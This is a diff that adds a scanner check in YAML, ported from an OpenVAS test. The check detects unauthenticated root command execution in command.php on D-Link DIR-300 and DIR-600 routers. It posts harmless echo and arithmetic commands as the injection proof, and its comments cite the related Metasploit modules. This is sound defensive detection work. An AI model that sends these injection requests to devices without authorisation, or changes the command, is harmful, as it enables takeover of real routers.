@@ -1,0 +1,153 @@
+# D-Link DIR-300 rev B / DIR-600 — command.php unauthenticated OS command execution
+# (CVE-2013-10048, CVE-2013-10069 — disclosed Feb 2013 as s3cur1ty M1ADV2013-003,
+# EDB-24453; later abused by the IoT botnet "Reaper")
+#
+# Ported from OpenVAS/Greenbone NASL 2013/dlink/gb_dir600_dir300_rce_vuln_feb13.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.103656, GPL-2.0-only). The NASL POSTs `cmd=ls -l /;`
+# to /command.php without authentication and matches the directory listing
+# (`www`, `sbin`, `var`, `drwxrwxr-x`). command.php hands the `cmd` form field
+# to the shell as root and returns its output in the response body. Same
+# request as the Metasploit modules dlink_command_php_exec_noauth (telnetd spawn,
+# cited by CVE-2013-10048) and auxiliary/admin/http/dlink_dir_300_600_exec_noauth
+# (cited by CVE-2013-10069): both CVE records describe this one command.php sink,
+# so both are listed.
+#
+# Better than the NASL:
+#   - Proof: instead of listing `/`, the command is `echo NOCTIS`expr a '*' b``
+#     with two random 5-digit numbers, then (only if that gave no proof)
+#     `echo NOCTIS$((a*b))` in a second request. The product never appears in
+#     the request, so a page that reflects the posted field (even through a filter
+#     stripping `$`, `(`, `)` or backticks) cannot match. Two forms because old
+#     BusyBox msh lacks $((...)) and minimal BusyBox builds may lack the expr
+#     applet; two requests because a shell that rejects $((...)) as a syntax
+#     error would void the whole line. Nothing is read or written on the device.
+#   - No dependency on the root filesystem layout: the NASL needs `www`, `sbin`,
+#     `var` AND a `drwxrwxr-x` entry in `ls -l /`, which other firmware builds
+#     (different mount permissions, a read-only squashfs root showing
+#     `drwxr-xr-x`) do not print — false negatives the arithmetic proof avoids.
+#   - No product-detection pre-gate: the NASL only runs when a prior D-Link
+#     detection identified a DIR-300/600 on the port; a rebranded or OEM build
+#     (Alpha Networks firmware is shared across vendors) is still tested here.
+# The body is sent raw, like the NASL and both Metasploit modules (no percent-
+# encoding: the device's form parser is not known to decode it), hence a product
+# rather than a sum — a raw `+` would decode to a space on a parser that does.
+# Operands stay in 20000..46000 so the product fits a signed 32-bit integer:
+# old 32-bit MIPS BusyBox builds compute expr / $((...)) in a C long.
+# Keeps the NASL's `Cookie: uid=<random>` and Referer headers (harmless; kept
+# so the request matches the one the NASL was validated with).
+# CVSS 9.8 is the NVD v3.1 score of both CVE records.
+uid: 0471a2d9-fa45-4eb1-b79f-c694414ce0e6
+name: "D-Link DIR-300 / DIR-600 command.php unauthenticated command execution"
+description: |
+  Detects the unauthenticated OS command execution in the command.php page of
+  D-Link DIR-300 rev B (firmware 2.13 and earlier) and DIR-600 (firmware
+  2.14b01 and earlier) routers, which runs the posted `cmd` field through the
+  shell as root and returns its output. The feed sends an unauthenticated POST
+  to /command.php whose `cmd` is a harmless command printing NOCTIS followed by
+  the product of two random numbers, computed with `expr`; when that gives no
+  proof, a second request computes it with shell arithmetic instead. The
+  finding fires when the computed product comes back in the response, which only
+  happens when the router ran the command without asking for a password.
+  Nothing is read or written on the device.
+cves: [CVE-2013-10048, CVE-2013-10069]
+cvss: 9.8
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [dlink, dir-300, dir-600, router, rce, command-injection, pre-auth, intrusive, reaper, iot]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2013-10048"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2013-10069"
+  - "https://www.exploit-db.com/exploits/24453"
+  - "http://www.s3cur1ty.de/m1adv2013-003"
+  - "https://github.com/rapid7/metasploit-framework/blob/master/modules/exploits/linux/http/dlink_command_php_exec_noauth.rb"
+
+steps:
+  # Pre-initialise the stored results read by the confirm conditions.
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: init-inj2
+    action: set_var
+    var_name: inj2
+    var_value: {status: 0, body: ""}
+
+  # Random operands; only their product (never sent) proves execution.
+  - id: build
+    action: script
+    store_as: p
+    code: |
+      let a = rand_int(20000, 46000);
+      let b = rand_int(20000, 46000);
+      #{ a: "" + a, b: "" + b, marker: "NOCTIS" + (a * b), uid: rand_hex(8) }
+
+  # 1st form: cmd = echo NOCTIS`expr a '*' b` (any Bourne shell, BusyBox msh
+  # too). The body goes out verbatim (http_request does not normalise it).
+  - id: inject
+    action: http_request
+    method: POST
+    path: "/command.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded; charset=UTF-8"
+      Referer: "{{scheme}}://{{target_host}}/"
+      Cookie: "uid={{p.uid}}"
+    body: "cmd=echo NOCTIS`expr {{p.a}} '*' {{p.b}}`;"
+    store_as: inj
+
+  - id: check-expr
+    action: script
+    store_as: hit
+    code: |
+      type_of(inj.body) == "string" && stridx(inj.body, p.marker) >= 0
+
+  # 2nd form, only when the 1st gave no proof (BusyBox without the expr
+  # applet): cmd = echo NOCTIS$((a*b)). Sent separately so a shell that
+  # rejects $((...)) as a syntax error cannot also void the expr form.
+  - id: inject-arith
+    action: http_request
+    method: POST
+    path: "/command.php"
+    port: "{{port}}"
+    condition: "hit == false"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded; charset=UTF-8"
+      Referer: "{{scheme}}://{{target_host}}/"
+      Cookie: "uid={{p.uid}}"
+    body: "cmd=echo NOCTIS$(({{p.a}}*{{p.b}}));"
+    store_as: inj2
+
+  - id: confirm-expr
+    action: match
+    source: inj.body
+    pattern: "NOCTIS[0-9]{9,10}"
+    condition: "hit == true"
+    on_match:
+      finding:
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "Unauthenticated POST /command.php ran `echo NOCTIS` + `expr {{p.a}} '*' {{p.b}}` and returned the shell-computed marker {{p.marker}} at {{target_host}}:{{port}}"
+      stop: true
+
+  - id: confirm-arith
+    action: match
+    source: inj2.body
+    pattern: "NOCTIS[0-9]{9,10}"
+    condition: "hit == false && type_of(inj2.body) == \"string\" && stridx(inj2.body, p.marker) >= 0"
+    on_match:
+      finding:
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "Unauthenticated POST /command.php ran `echo NOCTIS$(({{p.a}}*{{p.b}}))` and returned the shell-computed marker {{p.marker}} at {{target_host}}:{{port}}"
+      stop: true
